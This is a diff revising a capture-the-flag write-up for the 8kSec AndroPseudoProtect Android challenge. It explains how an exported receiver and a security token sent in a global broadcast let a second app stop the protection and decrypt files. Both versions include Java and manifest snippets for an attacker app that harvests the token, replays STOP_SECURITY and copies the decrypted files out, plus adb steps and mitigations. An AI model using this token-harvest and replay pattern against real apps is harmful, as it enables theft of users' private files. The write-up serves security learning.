@@ -1,115 +1,115 @@
 ---
 title: "AndroPseudoProtect - 8kSec (The Ultimate Device Security Challenge)"
 published: 2026-08-01
-description: "A full walkthrough of the 8kSec AndroPseudoProtect challenge: an exported receiver and service with no permission, plus an auth token the app broadcasts to the whole system, let any installed app stop the protection and walk off with the decrypted files - no root."
+description: "A full walkthrough of the 8kSec AndroPseudoProtect challenge: an exported receiver and service with no permission, plus an auth token the app broadcasts to the whole system, let any installed app stop the protection, force decryption, and walk off with the plaintext files - no root."
 image: "/img/certs/8ksec/andropseudoprotect.jpg"
 tags: [android, 8ksec, mobile-hacking-lab, ipc, broadcast-receiver, exported-components, jni, ida, reverse-engineering]
 category: "mobile"
+chain: ["Victim taps Enable Protection", "token broadcast to all apps", "harvest token from the broadcast", "replay STOP_SECURITY → decrypt", "DECRYPTION_COMPLETE → exfiltrate plaintext"]
 draft: false
 ---
 
 ## The challenge
 
-AndroPseudoProtect is a file-protection app: you press *Enable Protection*, it encrypts your files, and they are supposed to stay safe until you turn it off with the right token. The target package is `com.eightksec.andropseudoprotect`, and the goal is to build a **malicious app that disables the protection and exfiltrates the now-decrypted files** - on a non-rooted device, Android 8 through 15, with no special privileges beyond what a normal app can ask for.
+AndroPseudoProtect - *The Ultimate Device Security Challenge* - is a file-protection app: tap **Enable Protection** and it encrypts your files; the protection is gated by a security token the app keeps in a native library. The target package is `com.eightksec.andropseudoprotect`. The task is to defeat the protection from a second, unprivileged app - **stop the security, get the files back in plaintext, and exfiltrate them** - and to do it without hardcoding the token (we must obtain it "through normal user interaction").
 
-The whole security model rests on a `security_token`, and the app goes to some trouble to hide that token inside native code. The irony of the challenge is that we never have to break that - the app hands the token to us itself.
+The whole thing hinges on two classic IPC mistakes compounding: components exported without a permission, and a secret the app helpfully broadcasts to everyone.
 
-Tools: **jadx-gui** for the Java side, **IDA Pro** to confirm the native token, **Android Studio** to build the attacker app, and **adb**.
+Tools: **jadx-gui** for the static review, **IDA Pro** to confirm where the token comes from, and **Android Studio** for the attacker app.
 
-## Reading the app in jadx-gui
+## Reading the manifest in jadx-gui
 
-Open the APK in **jadx-gui** and the problem is in the manifest and a couple of components.
+Open the APK in **jadx-gui**. Both the receiver and the service that drive the protection are **exported with no `android:permission`**:
 
-The two components that drive protection - a `BroadcastReceiver` and a `Service` - are both **exported** with **no `android:permission`**:
+| Component | Finding |
+|---|---|
+| `SecurityReceiver` | `exported=true`, no permission |
+| `SecurityService` | `exported=true`, no permission |
+| `SecurityUtils.getSecurityToken()` | returns a hardcoded string from a `.so` |
+| `MainActivity.startSecurity()` | **broadcasts the token to every app** |
 
-```xml
-<receiver android:name=".SecurityReceiver" android:exported="true"/>
-<service  android:name=".SecurityService"  android:exported="true"/>
-```
+So any app can send intents to `SecurityReceiver` and `SecurityService`. The only thing protecting the sensitive `STOP_SECURITY` action is a token check - and that is where the second mistake comes in.
 
-And `MainActivity.startSecurity()`, the code behind the *Enable Protection* button, announces the action to the **whole system** with a global broadcast that carries the token in its extras:
+## The leak: a token broadcast to the whole system
+
+Reading `MainActivity.startSecurity()`, the app builds an intent carrying the real security token and then does two things with it - one fine, one fatal:
 
 ```java
-// simplified from the decompiled MainActivity
-void startSecurity() {
-    String token = NativeLib.getSecurityToken();     // from libsecurity-native.so
-    Intent i = new Intent("com.eightksec.andropseudoprotect.START_SECURITY");
-    i.putExtra("security_token", token);
-    sendBroadcast(i);                                 // no receiver permission - anyone can hear it
-}
+Intent intent = new Intent();
+intent.setAction(SecurityService.ACTION_START_SECURITY);
+intent.putExtra(SecurityService.EXTRA_SECURITY_TOKEN,
+                securityUtils.getSecurityToken());   // the real token
+
+startService(intent2);    // direct, explicit service call - fine
+sendBroadcast(intent);    // VULNERABILITY: token goes to EVERY registered receiver
 ```
 
-That single line is the whole challenge: a global `sendBroadcast()` with the secret token inside, and no `receiverPermission`. Any app that registers for that action receives the token in cleartext.
-
-## The token in native code
-
-The token itself is produced in native code (`libsecurity-native.so`). Loading the library in **IDA Pro** and reading `Java_..._getSecurityToken()` confirms where the value comes from, which is the "hard" path the challenge expects you to reverse. But we do not actually need it: because `MainActivity` broadcasts the token the moment the user enables protection, we can simply listen for it.
+That `sendBroadcast()` is **unprotected** - no receiver permission, no explicit target. Any app that registered for `com.eightksec.andropseudoprotect.START_SECURITY` receives the intent, including the `security_token` extra. The token lives in native code (`IDA Pro` confirms `getSecurityToken()` returns it from `libsecurity-native.so`), but we never need to pull it out of the `.so`: the app hands it to us the instant the user taps **Enable Protection**.
 
 ## The attack chain
 
-Putting it together:
+The "normal user interaction" the challenge asks for is simply the victim enabling protection. From there:
 
 ```text
-Victim presses "Enable Protection"
-        │
-        ▼
-MainActivity broadcasts START_SECURITY + token   (global, no receiver permission)
-        │
-        ▼
-TokenHarvesterReceiver (our app) hears it → extracts security_token
-        │
-        ▼
-We send STOP_SECURITY + token to SecurityReceiver (exported, no permission)
-        │
-        ▼
-SecurityService.stopSecurity() → decrypts every protected file
-        │
-        ▼
-FileExfilService (our app) copies the plaintext files to our private storage
+Victim taps "Enable Protection"
+   → MainActivity.startSecurity() broadcasts ACTION_START_SECURITY + TOKEN
+      → our TokenHarvesterReceiver catches the broadcast and reads the token
+         → we sendBroadcast(ACTION_STOP_SECURITY + TOKEN)
+            → victim SecurityReceiver forwards it to SecurityService
+               → token matches → stopSecurity() → startDecryption() (files become plaintext)
+                  → app broadcasts DECRYPTION_COMPLETE
+                     → our DecryptionCompleteReceiver starts FileExfilService → files copied out
 ```
 
-## Harvesting the token
-
-Our receiver does not hardcode anything - it reads the token straight out of the victim's own broadcast:
-
-```java
-public class TokenHarvesterReceiver extends BroadcastReceiver {
-    @Override public void onReceive(Context ctx, Intent intent) {
-        String token = intent.getStringExtra("security_token");   // handed to us
-        // immediately turn the protection back off, with the victim's own token
-        Intent stop = new Intent("com.eightksec.andropseudoprotect.STOP_SECURITY");
-        stop.setClassName("com.eightksec.andropseudoprotect", ".SecurityReceiver");
-        stop.putExtra("security_token", token);
-        ctx.sendBroadcast(stop);
-        // then kick off exfiltration of the now-decrypted files
-        ctx.startForegroundService(new Intent(ctx, FileExfilService.class));
-    }
-}
-```
-
-If for some reason the live broadcast was missed, the fallback is the static value we read from `libsecurity-native.so` in IDA - but in practice the dynamic path is all we need.
+Every privileged step is performed by the victim app with its own token; we only ever relay.
 
 ## Building the attacker app
 
-In **Android Studio** we build an app that registers `TokenHarvesterReceiver` for the `START_SECURITY` action and includes a small `FileExfilService` to copy the decrypted files out. The permissions it asks for are ordinary ones - no root, nothing exotic:
+Three small components. First, harvest the token from the victim's own leaky broadcast - **no hardcoding**, we read it at runtime:
 
-- `MANAGE_EXTERNAL_STORAGE` - to read the victim's files once they are decrypted.
-- `FOREGROUND_SERVICE` + `POST_NOTIFICATIONS` - to run the exfiltration in the background.
-- `RECEIVE_BOOT_COMPLETED` - to persist across reboots and keep listening.
+```java
+// TokenHarvesterReceiver.onReceive()
+String token = intent.getStringExtra("security_token");   // handed to us by the victim
+Intent stop = new Intent("com.eightksec.andropseudoprotect.STOP_SECURITY");
+stop.putExtra("security_token", token);                   // replay with the real token
+context.sendBroadcast(stop);
+```
+
+Then catch the completion broadcast and kick off exfiltration:
+
+```java
+// DecryptionCompleteReceiver.onReceive()
+context.startService(new Intent(context, FileExfilService.class));  // copies the now-plaintext files
+```
+
+Our manifest registers both receivers for the victim's actions and requests only what the lab explicitly allows for the exfil (storage to read the files, a foreground service to run) - **no root, no system permissions**:
+
+```xml
+<receiver android:name=".TokenHarvesterReceiver" android:exported="true">
+  <intent-filter><action android:name="com.eightksec.andropseudoprotect.START_SECURITY"/></intent-filter>
+</receiver>
+<receiver android:name=".DecryptionCompleteReceiver" android:exported="true">
+  <intent-filter><action android:name="com.eightksec.andropseudoprotect.DECRYPTION_COMPLETE"/></intent-filter>
+</receiver>
+```
 
 ## Running it
 
-Install both apps, then simply let the victim do the one normal thing the app invites them to do - press *Enable Protection*:
+Install both apps, open the attacker once so its receivers are registered, then on the victim tap **Enable Protection**. That single tap leaks the token, our receiver replays `STOP_SECURITY`, the service decrypts, and the completion broadcast triggers the exfil service:
 
 ```bash
 adb install -r AndroPseudoProtect.apk
-adb install -r attacker.apk
+adb install -r AttackerPoC.apk
+adb shell am start -n com.attacker.andropseudo_poc/.MainActivity   # register receivers
+# on the victim app: tap "Enable Protection"
+adb logcat | grep -iE "token|STOP_SECURITY|DECRYPTION_COMPLETE|FileExfil"
 ```
 
-The instant protection is enabled, our receiver catches the token, replays it to `SecurityReceiver` to stop the protection, `SecurityService.stopSecurity()` decrypts everything, and our service copies the plaintext out. No root, no special permissions, works across Android 8 - 15.
+The files end up copied into the attacker's private directory, in plaintext. No root, works across Android 8–15.
 
 ## Mitigations
 
-- **Never put a secret in a global broadcast.** Use `LocalBroadcastManager` / an in-process channel, or at the very least `sendBroadcast(intent, receiverPermission)` so the token cannot cross the app boundary.
-- **Guard the receiver and service.** `SecurityReceiver` and `SecurityService` should be `exported="false"`, or protected with a `signature`-level permission so only the app itself can drive them.
-- **Hiding the token in native code is not protection** when the app then hands it out - reversing `libsecurity-native.so` was never required.
+- **Never send auth tokens in unprotected broadcasts.** Use `sendBroadcast(intent, receiverPermission)` or `LocalBroadcastManager`, or an explicit intent targeting your own component.
+- **Protect exported components with a `signature`-level permission**, and do not export `SecurityService` at all if it does not need external callers.
+- **Use challenge-response, not a static token**, and bind it to the calling UID / package signature rather than a value anyone who receives the broadcast can replay.
+- **Do not keep a "stop + decrypt" action reachable by IPC** without authenticating the caller - a secret that is broadcast is not a secret.
